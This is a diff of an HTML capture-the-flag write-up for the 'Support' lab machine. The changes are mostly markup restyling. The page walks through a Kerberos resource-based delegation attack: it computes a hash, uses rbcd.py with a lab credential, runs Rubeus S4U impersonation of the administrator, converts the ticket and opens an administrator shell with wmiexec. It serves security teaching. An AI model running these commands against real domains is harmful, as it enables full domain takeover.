-        <pre><code>python3 -c "import hashlib; print(hashlib.new('md4', 'passtopass'.encode('utf-16le')).hexdigest())"</code></pre>
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./ims/hash.png" alt="RC4 hash calculation" style="max-width: 100%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+
+        <h3>Step 2 - Calculate RC4 Hash</h3>
+        <p>
+          I calculated the RC4 (NTLM) hash of the fake machine account's password, which would be required
+          for the attack.
+        </p>
+
+        <pre data-lang="bash"><code>python3 -c "import hashlib; print(hashlib.new('md4', 'passtopass'.encode('utf-16le')).hexdigest())"</code></pre>
+
+        <figure>
+          <img src="./ims/hash.png" alt="NTLM hash calculation for the fake machine account" />
+          <figcaption>NTLM hash for <code>ANR$</code></figcaption>
+        </figure>
+
         <div class="highlight-box">
           <strong>NTLM Hash:</strong> <code>c8985874e37925d423423b330fe4e905</code>
         </div>
-        <h3>Step 3 Configure RBCD on Domain Controller</h3>
-        <p>Using the <code>rbcd.py</code> script module, I granted the fake machine account <code>ANR$</code> 
-        the right to impersonate any user on the Domain Controller <code>DC$</code>.</p>
-        <pre><code>python3 rbcd.py -delegate-from 'ANR$' -delegate-to 'DC$' -action write 'support.htb/support:Ironside47pleasure40Watchful' -dc-ip $TARG_IP</code></pre>
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./ims/delegate.png" alt="RBCD delegation configuration" style="max-width: 100%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
-        <h3>Step 4 Request Administrator Ticket via S4U2Proxy</h3>
-        <p>I uploaded <code>Rubeus2.exe</code> to the Domain Controller using my existing WinRM session and 
-        executed the <strong>S4U2Proxy attack</strong>.</p>
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./ims/upload_rubeus.png" alt="Uploading Rubeus" style="max-width: 100%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
-        <pre><code>*Evil-WinRM* PS C:\Users\support\Desktop> .\Rubeus2.exe s4u /user:ANR$ /rc4:c8985874e37925d423423b330fe4e905 /impersonateuser:administrator /msdsspn:cifs/dc.support.htb /outfile:admin.kirbi</code></pre>
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./ims/rb1.png" alt="Rubeus execution 1" style="max-width: 100%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./ims/rb2.png" alt="Rubeus execution 2" style="max-width: 100%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./ims/rb3.png" alt="Rubeus execution 3" style="max-width: 100%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./ims/ticket_kirbi.png" alt="Ticket kirbi file" style="max-width: 100%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./ims/get_ticket_.png" alt="Ticket obtained" style="max-width: 100%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
-        <h2 id="phase8">Phase 8 Domain Compromise</h2>
+
+        <h3>Step 3 - Configure RBCD on Domain Controller</h3>
         <p>
-          The Domain Controller trusting the RBCD configuration that I had previously set, issued a valid 
+          Using the <code>rbcd.py</code> script module, I granted the fake machine account <code>ANR$</code>
+          the right to impersonate any user on the Domain Controller <code>DC$</code>.
+        </p>
+
+        <pre data-lang="bash"><code>python3 rbcd.py -delegate-from 'ANR$' -delegate-to 'DC$' -action write \
+  'support.htb/support:Ironside47pleasure40Watchful' -dc-ip $TARG_IP</code></pre>
+
+        <figure>
+          <img src="./ims/delegate.png" alt="rbcd.py output confirming delegation configuration" />
+          <figcaption>RBCD delegation configured</figcaption>
+        </figure>
+
+        <h3>Step 4 - Request Administrator Ticket via S4U2Proxy</h3>
+        <p>
+          I uploaded <code>Rubeus2.exe</code> to the Domain Controller using my existing WinRM session and
+          executed the <strong>S4U2Proxy attack</strong>.
+        </p>
+
+        <figure>
+          <img src="./ims/upload_rubeus.png" alt="Uploading Rubeus2.exe to the Domain Controller" />
+          <figcaption>Uploading <code>Rubeus2.exe</code></figcaption>
+        </figure>
+
+        <pre data-lang="powershell"><code>*Evil-WinRM* PS C:\Users\support\Desktop&gt; .\Rubeus2.exe s4u /user:ANR$ \
+  /rc4:c8985874e37925d423423b330fe4e905 /impersonateuser:administrator \
+  /msdsspn:cifs/dc.support.htb /outfile:admin.kirbi</code></pre>
+
+        <figure>
+          <img src="./ims/rb1.png" alt="Rubeus S4U2Proxy - step 1" />
+          <figcaption>Rubeus S4U2Proxy - step 1</figcaption>
+        </figure>
+
+        <figure>
+          <img src="./ims/rb2.png" alt="Rubeus S4U2Proxy - step 2" />
+          <figcaption>Rubeus S4U2Proxy - step 2</figcaption>
+        </figure>
+
+        <figure>
+          <img src="./ims/rb3.png" alt="Rubeus S4U2Proxy - step 3" />
+          <figcaption>Rubeus S4U2Proxy - step 3</figcaption>
+        </figure>
+
+        <figure>
+          <img src="./ims/ticket_kirbi.png" alt="admin.kirbi ticket file created" />
+          <figcaption>Resulting <code>admin.kirbi</code> ticket</figcaption>
+        </figure>
+
+        <figure>
+          <img src="./ims/get_ticket_.png" alt="Service ticket obtained for Administrator" />
+          <figcaption>Service ticket obtained for Administrator</figcaption>
+        </figure>
+
+        <h2 id="phase8">Phase 8 - Domain Compromise</h2>
+        <p>
+          The Domain Controller trusting the RBCD configuration that I had previously set, issued a valid
           service ticket for the Administrator user.
         </p>
         <p>
-          When I requested a <strong>Kerberos ticket</strong> for the <strong>Administrator user</strong> 
-          via the <code>ANR$</code> account using Rubeus, the Domain Controller <strong>trusted</strong> 
-          the request because of the RBCD configuration I had previously set. The DC issued a valid service 
-          ticket for the Administrator user, which I then used to authenticate to the Domain Controller as 
+          When I requested a <strong>Kerberos ticket</strong> for the <strong>Administrator user</strong>
+          via the <code>ANR$</code> account using Rubeus, the Domain Controller <strong>trusted</strong>
+          the request because of the RBCD configuration I had previously set. The DC issued a valid service
+          ticket for the Administrator user, which I then used to authenticate to the Domain Controller as
           <strong>NT AUTHORITY\SYSTEM</strong>, achieving full domain compromise.
         </p>
+
         <h3>Ticket Conversion</h3>
-        <p>I converted the Kerberos ticket from <code>.kirbi</code> to <code>.ccache</code> format and 
-        authenticated to the Domain Controller as NT AUTHORITY\SYSTEM.</p>
-        <pre><code>impacket-ticketConverter admin_cifs_dc.support.htb.kirbi admin.ccache</code></pre>
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./ims/convert_ticket.png" alt="Ticket conversion" style="max-width: 100%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+        <p>
+          I converted the Kerberos ticket from <code>.kirbi</code> to <code>.ccache</code> format and
+          authenticated to the Domain Controller as NT AUTHORITY\SYSTEM.
+        </p>
+
+        <pre data-lang="bash"><code>impacket-ticketConverter admin_cifs_dc.support.htb.kirbi admin.ccache</code></pre>
+
+        <figure>
+          <img src="./ims/convert_ticket.png" alt="Converting kirbi ticket to ccache format" />
+          <figcaption><code>.kirbi</code> → <code>.ccache</code> conversion</figcaption>
+        </figure>
+
         <h3>Activating the Ticket</h3>
         <p>I set the ticket as the active credential cache for Kerberos authentication.</p>
-        <pre><code>export KRB5CCNAME=$(pwd)/admin.ccache</code></pre>
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./ims/run_ticket.png" alt="Running ticket" style="max-width: 100%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+
+        <pre data-lang="bash"><code>export KRB5CCNAME=$(pwd)/admin.ccache</code></pre>
+
+        <figure>
+          <img src="./ims/run_ticket.png" alt="Ticket loaded into the current session" />
+          <figcaption>Loading the ticket</figcaption>
+        </figure>
+
         <h3>Verifying the Ticket</h3>
         <p>I confirmed the ticket was successfully loaded using <code>klist</code>.</p>
-        <pre><code>klist</code></pre>
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./ims/check_ticket.png" alt="Checking ticket" style="max-width: 100%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
+
+        <pre data-lang="bash"><code>klist</code></pre>
+
+        <figure>
+          <img src="./ims/check_ticket.png" alt="klist output confirming Kerberos ticket" />
+          <figcaption>Verifying the ticket with <code>klist</code></figcaption>
+        </figure>
+
         <h3>Administrator Access</h3>
         <p>Finally, I authenticated to the Domain Controller as the Administrator with Kerberos authentication.</p>
-        <pre><code>impacket-wmiexec -k -no-pass administrator@dc.support.htb</code></pre>
-        <p>Once connected, I navigated to the Administrator's desktop and found the <strong>root flag</strong> 
-        as proof of full domain compromise.</p>
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./ims/rootaccess.png" alt="Root access" style="max-width: 100%; border-radius: 8px; border: 1px solid var(--border-color);" />
+
+        <pre data-lang="bash"><code>impacket-wmiexec -k -no-pass administrator@dc.support.htb</code></pre>
+
+        <p>
+          Once connected, I navigated to the Administrator's desktop and found the <strong>root flag</strong>
+          as proof of full domain compromise.
+        </p>
+
+        <figure>
+          <img src="./ims/rootaccess.png" alt="WMI exec session as Administrator" />
+          <figcaption>Administrator shell via <code>wmiexec</code></figcaption>
+        </figure>
+
+        <figure>
+          <img src="./ims/root_flag.png" alt="Root flag captured - full domain compromise" />
+          <figcaption>Root flag captured</figcaption>
+        </figure>
+
+        <div class="success-box">
+          <strong>Root flag obtained.</strong> Full domain compromise achieved.
         </div>
-        <div style="text-align: center; margin: 20px 0;">
-          <img src="./ims/root_flag.png" alt="Root flag" style="max-width: 100%; border-radius: 8px; border: 1px solid var(--border-color);" />
-        </div>
-        <div class="success-box" style="border-left-color: #00c853;">
-          <strong>Root Flag Obtained!</strong> Full domain compromise achieved
-        </div>
-        
+
+        <figure>
+          <img src="./ims/attackpath.png" alt="Attack path diagram from SMB enumeration to Domain Compromise" />
+          <figcaption>Full attack path - from anonymous SMB to Domain Admin</figcaption>
+        </figure>
+
+        <hr />
+
         <div class="info-box">
-          <strong>Disclaimer:</strong> All activities in this writeup were conducted within a fully authorized, isolated laboratory environment These techniques are presented solely for educational and defensive security purposes
+          <strong>Disclaimer:</strong> All activities in this writeup were conducted within a fully
+          authorized, isolated laboratory environment. These techniques are presented solely for
+          educational and defensive security purposes.
         </div>
-      </div>
+      </article>
+
       <footer class="writeup-footer">
         <a href="../../../#writeups" class="back-link">
-          <i class="fas fa-arrow-left"></i> Back to Writeups
+          <i class="fas fa-arrow-left" aria-hidden="true"></i> Back to Writeups
         </a>
         <div class="share-links">
-         
           <a href="#" aria-label="Share on LinkedIn" title="Share on LinkedIn">
-            <i class="fab fa-linkedin-in"></i>
+            <i class="fab fa-linkedin-in" aria-hidden="true"></i>
           </a>
-          <a href="https://github.com/anxs3c/Support_Machine_Writeup" target="_blank" aria-label="View on GitHub" title="View on GitHub">
-            <i class="fab fa-github"></i>
+          <a href="https://github.com/anxs3c/Support_Machine_Writeup" target="_blank" rel="noopener" aria-label="View on GitHub" title="View on GitHub">
+            <i class="fab fa-github" aria-hidden="true"></i>
           </a>
         </div>
       </footer>
     </div>
   </main>
+
   <footer class="footer">
     <div class="container">
       <div class="footer-grid">
@@ -554,20 +717,11 @@ python3 addcomputer.py -computer-name 'ANR$' -computer-pass "passtopass" -dc-hos
       </div>
     </div>
   </footer>
-  <button class="back-to-top" id="backToTop">
-    <i class="fas fa-arrow-up"></i>
+
+  <button class="back-to-top" id="backToTop" aria-label="Back to top">
+    <i class="fas fa-arrow-up" aria-hidden="true"></i>
   </button>
+
   <script src="../../../js/main.js"></script>
-  <script>
-    document.addEventListener('DOMContentLoaded', function() {
-      const progressBar = document.getElementById('writeupProgress');
-      window.addEventListener('scroll', function() {
-        const scrollTop = window.scrollY;
-        const docHeight = document.documentElement.scrollHeight - window.innerHeight;
-        const progress = (scrollTop / docHeight) * 100;
-        progressBar.style.width = progress + '%';
-      });
-    });
-  </script>
 </body>
 </html>
